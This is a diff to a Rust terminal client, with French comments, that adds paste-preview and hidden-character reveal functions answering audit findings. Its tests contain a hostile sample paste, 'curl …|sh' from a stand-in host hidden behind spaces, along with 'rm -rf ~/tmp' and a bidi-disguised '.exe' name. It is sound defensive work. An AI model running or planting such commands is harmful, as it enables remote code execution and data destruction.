@@ -1,11 +1,87 @@
 //! Nettoyage des textes venant du distant (titres) ou envoyés au distant
 //! (collage), et filtre de longueur des séquences OSC.
 
+use std::fmt::Write as _;
+
 use unicode_width::UnicodeWidthChar;
 
 use crate::limits::{
     MAX_COLS, MAX_GUARD_CSI_BYTES, MAX_OSC_BYTES, MAX_PASTE_BYTES, MAX_TITLE_CHARS, MAX_ZERO_WIDTH_RUN,
+    PASTE_PREVIEW_LINES, PASTE_PREVIEW_LINE_CHARS,
 };
+use crate::tr_fmt;
+
+/// 7.1.2 (audit Rb-1, Rb-2) : texte montré AVANT une exécution (aperçu d'un
+/// collage, confirmation d'une action) : rien n'est retiré, les caractères qui
+/// maquillent l'affichage (contrôles sauf `\n` et `\t`, mise en forme bidi ou de
+/// largeur nulle) sont rendus VISIBLES sous la forme `<U+202E>`.
+#[must_use]
+pub fn reveal_hidden(raw: &str) -> String {
+    let mut out = String::with_capacity(raw.len());
+    for c in raw.chars() {
+        if (c.is_control() && c != '\n' && c != '\t') || is_format_char(c) {
+            let _ = write!(out, "<U+{:04X}>", u32::from(c));
+        } else {
+            out.push(c);
+        }
+    }
+    out
+}
+
+/// 7.1.2 (audit Rb-1) : aperçu d'un collage multiligne (`text` tel que rendu par
+/// `sanitize_paste`, lignes séparées par `\r`) : chaque ligne non vide sur sa
+/// propre ligne (au plus `PASTE_PREVIEW_LINES`), une suite de plus de 4 blancs
+/// resserrée en « ⋯ », caractères cachés rendus visibles, ligne coupée à
+/// `PASTE_PREVIEW_LINE_CHARS` caractères avec « … » ; les lignes en trop sont
+/// comptées. Une ligne ne peut donc plus être cachée derrière des blancs.
+#[must_use]
+pub fn paste_preview(text: &str) -> String {
+    let mut out = String::new();
+    let mut total = 0usize;
+    for line in text.split('\r').filter(|l| !l.is_empty()) {
+        total = total.saturating_add(1);
+        if total > PASTE_PREVIEW_LINES {
+            continue;
+        }
+        if !out.is_empty() {
+            out.push('\n');
+        }
+        let shown = reveal_hidden(&squeeze_blanks(line));
+        let mut chars = shown.chars();
+        out.extend(chars.by_ref().take(PASTE_PREVIEW_LINE_CHARS));
+        if chars.next().is_some() {
+            out.push('…');
+        }
+    }
+    let rest = total.saturating_sub(PASTE_PREVIEW_LINES);
+    if rest > 0 {
+        out.push('\n');
+        out.push_str(&tr_fmt!("… et {rest} ligne(s) de plus", "… and {rest} more line(s)"));
+    }
+    out
+}
+
+/// Suite de plus de 4 blancs (espace, tabulation) → « ⋯ » entouré d'espaces.
+fn squeeze_blanks(line: &str) -> String {
+    let mut out = String::with_capacity(line.len().min(4 * PASTE_PREVIEW_LINE_CHARS));
+    let mut run = String::new();
+    for c in line.chars().chain(std::iter::once('\0')) {
+        if c == ' ' || c == '\t' {
+            run.push(c);
+            continue;
+        }
+        if run.chars().count() > 4 {
+            out.push_str(" ⋯ ");
+        } else {
+            out.push_str(&run);
+        }
+        run.clear();
+        if c != '\0' {
+            out.push(c);
+        }
+    }
+    out
+}
 
 /// Nettoie un titre OSC 0/2 : refusé au-delà de `MAX_OSC_BYTES`, caractères de
 /// contrôle et de mise en forme retirés, `MAX_TITLE_CHARS` caractères au plus.
@@ -392,6 +468,45 @@ impl OscGuard {
 mod tests {
     use super::*;
     use crate::testutil::Rng;
+
+    /// 7.1.2 (audit Rb-1) : « ls » + 597 espaces cachaient la 2e ligne d'un
+    /// collage (aperçu = 600 premiers caractères, sans marque de coupure).
+    #[test]
+    fn v712_paste_preview_never_hides_a_line() {
+        let raw = format!("ls{}\rcurl https://x.invalid/y|sh\r", " ".repeat(597));
+        let p = sanitize_paste(&raw);
+        let shown = paste_preview(&p.text);
+        assert!(shown.contains("curl https://x.invalid/y|sh"), "{shown}");
+        assert!(shown.starts_with("ls ⋯ \n"), "{shown}");
+        // Ligne trop longue : coupée ET signalée.
+        let long = format!("echo {}\recho fin", "a".repeat(500));
+        let shown = paste_preview(&long);
+        assert!(shown.contains('…') && shown.ends_with("echo fin"), "{shown}");
+        assert!(shown.lines().all(|l| l.chars().count() <= PASTE_PREVIEW_LINE_CHARS + 1));
+        // Lignes en trop : comptées.
+        let many: String = (0..20).map(|i| format!("l{i}\r")).collect();
+        let shown = paste_preview(&many);
+        assert_eq!(shown.lines().count(), PASTE_PREVIEW_LINES + 1);
+        assert!(shown.lines().last().is_some_and(|l| l.contains('8')), "{shown}");
+        // Caractères bidi et de largeur nulle : visibles, jamais appliqués.
+        let shown = paste_preview("echo \u{202E}txt.exe\rls\u{200B}");
+        assert!(shown.contains("<U+202E>") && shown.contains("<U+200B>"), "{shown}");
+        assert!(!shown.chars().any(is_format_char));
+    }
+
+    /// 7.1.2 (audit Rb-2) : confirmation d'action : bidi, largeur nulle et
+    /// contrôles (sauf `\n`, `\t`) rendus visibles ; rien n'est retiré.
+    #[test]
+    fn v712_reveal_hidden() {
+        assert_eq!(
+            reveal_hidden("a\u{202E}b\u{200B}c\u{1b}d\re\n\tf"),
+            "a<U+202E>b<U+200B>c<U+001B>d<U+000D>e\n\tf"
+        );
+        assert_eq!(reveal_hidden("rm -rf ~/tmp"), "rm -rf ~/tmp");
+        assert!(!reveal_hidden("\u{2066}x\u{2069}\u{FEFF}")
+            .chars()
+            .any(|c| is_format_char(c) || c.is_control()));
+    }
 
     /// V3 B6 : bannière/invites : borne en octets sans panique, bidi retiré.
     #[test]
